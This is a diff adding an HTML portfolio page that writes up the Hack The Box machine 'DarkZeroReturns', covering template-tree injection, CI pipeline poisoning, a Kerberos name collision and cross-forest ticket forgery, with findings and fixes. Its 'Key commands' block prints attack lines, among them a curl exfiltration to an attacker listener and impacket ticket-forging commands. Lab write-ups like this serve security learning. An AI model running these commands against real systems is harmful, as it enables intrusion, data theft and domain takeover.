@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="DarkZeroReturns (Hack The Box, Hard Windows) case study: a campaign editor compiled a user supplied template tree, a host-mode CI runner handed over the user flag, a principal name collision reached local root, and a forged home realm ticket carrying a group above the SID filtering range read the target forest's domain controller.">
+  <title>DarkZeroReturns: Case Study | ktito254</title>
+  <link rel="stylesheet" href="../assets/css/styles.css">
+  <script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap nav">
+      <a class="brand" href="../index.html" aria-label="Portfolio home">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true"><path d="M12 2 4 6v6c0 5 3.4 8.4 8 10 4.6-1.6 8-5 8-10V6l-8-4Z"/><path d="m9 12 2 2 4-4"/></svg>
+        <span>ktito254<span class="accent">//</span>lab</span>
+      </a>
+      <button class="nav-toggle" type="button" aria-label="Open navigation" aria-controls="nav-links">Menu</button>
+      <ul class="nav-links" id="nav-links">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="darkzeroreturns.html" aria-current="page">Case studies</a></li>
+        <li><a href="../index.html#approach">Approach</a></li>
+      </ul>
+    </div>
+  </header>
+  <main id="main">
+    <section class="hero">
+      <div class="wrap">
+        <p class="breadcrumb"><a href="../index.html">Home</a> / Case studies / DarkZeroReturns</p>
+        <p class="eyebrow">Hack The Box, authorized lab engagement</p>
+        <h1>DarkZeroReturns <span class="glow">/ Hard Windows</span></h1>
+        <p class="lede">A campaign editor compiled a user supplied template tree, a host-mode CI runner turned a review comment into code execution, a principal name collision reached local root, and a forged ticket for the home realm carried a group from the target forest straight past SID filtering to the domain controller's flag.</p>
+        <div class="btn-row">
+          <a class="btn btn-primary" href="../docs/darkzeroreturns-writeup.md"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M6 3h9l4 4v14H6z"/><path d="M9 12h7M9 16h7"/></svg>Technical writeup</a>
+          <a class="btn btn-secondary" href="../docs/darkzeroreturns-poc.py"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="m8 8-4 4 4 4m8-8 4 4-4 4M14 4l-4 16"/></svg>Proof of concept</a>
+          <a class="btn btn-secondary" href="../docs/darkzeroreturns-assessment-report.md"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M4 5h16v14H4zM4 9h16M9 9v10"/></svg>Stakeholder report</a>
+        </div>
+      </div>
+    </section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">01 / Result</p><h2>What was achieved</h2></div>
+      <div class="grid grid-3"><article class="card"><h3>Template tree to code execution</h3><p>The campaign message was accepted as a parsed tree. Building that tree with the library's own parser and altering one numeric literal ran code in the Node process as the application account.</p><span class="tag good">foothold</span></article><article class="card"><h3>Runner identity to local root</h3><p>A host-mode runner fired from a fork and a review comment returned the user flag, and its on-disk keytab plus a delegated OU was enough to mint a principal named after a local account.</p><span class="tag good">user flag</span></article><article class="card"><h3>Cross-forest ticket</h3><p>RC4 hardening broke the accepted forgery route. Forging the home realm ticket only, with the target forest's administrative group in the extra SIDs, let a real referral through and reached the second forest's controller.</p><span class="tag good">root flag</span></article></div>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">02 / Attack chain</p><h2>How the box fell</h2><p>Every step was re-executed against the assigned lab host; public writeups were used only as hypotheses.</p></div>
+      <ol class="steps"><li class="step"><strong>Compile a supplied tree</strong><span>Registered, found the character editor, and posted a campaign message whose numeric literal was replaced with an expression, generated from the library's own parser so the tree carried the metadata the compiler requires.</span></li><li class="step"><strong>Read the service account's directory</strong><span>Confirmed execution out of band, then read the configuration file in the account's home for database credentials.</span></li><li class="step"><strong>Follow credential reuse into the domain</strong><span>The application database held a password that authenticated a domain user over SSH; that user reached an internal Git service over SSPI.</span></li><li class="step"><strong>Poison the pipeline</strong><span>Forked the repository, added a workflow on the review comment trigger, opened a pull request and commented, which ran as the runner account on a host-mode runner and returned the user flag.</span></li><li class="step"><strong>Mint a name, take local root</strong><span>Used the runner's keytab to reach the directory, created a principal named after a local account in the OU the runner can write to, and let the local su implementation authorise it.</span></li><li class="step"><strong>Forge the right ticket</strong><span>Recovered a Domain Administrator credential from the same database, then forged a home realm ticket carrying the target forest's administrative group, collected the referral from the home KDC, and read the file with backup intent.</span></li></ol>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">03 / Findings</p><h2>Weaknesses and fixes</h2></div>
+      <table><thead><tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr></thead><tbody><tr><td>Campaign editor compiles a user supplied template tree</td><td class="sev critical">Critical</td><td>Accept template text only; never a pre-parsed tree.</td></tr><tr><td>Service account keeps the application and its secrets in its own home</td><td class="sev high">High</td><td>Move configuration to a managed secret store; give the account no home content.</td></tr><tr><td>Application database reuses a domain account password</td><td class="sev high">High</td><td>Separate application data from directory credentials; monitor for it.</td></tr><tr><td>CI runner registered in host mode on a domain-joined host</td><td class="sev critical">Critical</td><td>Require approval for fork workflows; use an unprivileged executor.</td></tr><tr><td>Runner keytab on disk with create rights in a delegated OU</td><td class="sev critical">Critical</td><td>Remove keytabs from job hosts; scope directory creation away from interactive identities.</td></tr><tr><td>Local su authorises a directory principal by name alone</td><td class="sev critical">Critical</td><td>Publish an explicit authorisation list; block principal and account name collisions.</td></tr><tr><td>Domain Administrator credential stored in application data</td><td class="sev critical">Critical</td><td>Keep tier zero credentials out of any store a web application can reach.</td></tr><tr><td>Custom group nested inside Backup Operators in the trusting forest</td><td class="sev critical">Critical</td><td>Remove well known group nesting; verify SID filtering against it.</td></tr></tbody></table>
+      <div class="callout"><p>The estate hardened the hard part: RC4 is disabled and cross-forest identifier history injection is refused. That is exactly what broke the accepted ticket forgery route, and exactly why the route that worked forges the home ticket only and lets the home KDC cut a genuine referral.</p></div>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head">
+        <p class="eyebrow">04 / Evidence</p>
+        <h2>Key commands</h2>
+      </div>
+      <pre><code># the tree has to come from the parser, or the compiler rejects it
+node -e "const h=require('handlebars');console.log(JSON.stringify(h.parse('{{a 1}}')))"
+# then: ast.body[0].params[0].value = "1,&lt;expression&gt;"
+POST /character/&lt;id&gt;   campaign_message = &lt;poisoned tree&gt;
+id  -&gt;  uid=996(app) gid=987(app)      # an error page is not a failed payload
+
+# the app account is nologin, so output comes back over a listener
+(&lt;command&gt;) 2&gt;&amp;1 | base64 -w0 | curl -s -X POST --data-binary @- http://&lt;lhost&gt;:&lt;lport&gt;/out
+
+# the runner executes fork content on a domain joined host
+.gitea/workflows/review.yml   on: pull_request_review_comment
+# fork, pull request, review comment  -&gt;  job runs as the runner account
+
+# local root needs no bug: a principal whose name matches a local account
+printf 'id\n' | ksu root -n root@&lt;realm&gt;
+#  -&gt; Account root: authorization for root@&lt;realm&gt; successful / uid=0(root)
+
+# cross-forest: RC4 forging fails, account AES keys fail, the referral does not
+ticketer.py -aesKey &lt;krbtgt aes256&gt; -domain &lt;home&gt; -domain-sid &lt;home sid&gt; \
+            -extra-sid &lt;target forest administrative group&gt; administrator
+getST.py -spn krbtgt/&lt;other forest&gt; -k -no-pass &lt;home&gt;/administrator
+getST.py -spn cifs/&lt;target dc&gt; -dc-ip &lt;target dc ip&gt; -k -no-pass &lt;home&gt;/administrator
+
+# and the last read needs backup semantics, not an ordinary open
+FILE_OPEN_FOR_BACKUP_INTENT = 0x00004000
+smb.openFile(tree, "Users\\Administrator\\Desktop\\root.txt",
+             creationOption=FILE_OPEN_FOR_BACKUP_INTENT | FILE_NON_DIRECTORY_FILE)
+#  -&gt; 34 bytes</code></pre>
+    </div></section>
+  </main>
+  <footer class="site-footer"><div class="wrap"><span>DarkZeroReturns case study · ktito254</span><span>Authorized lab work only · © <span id="year">2026</span></span></div></footer>
+</body>
+</html>
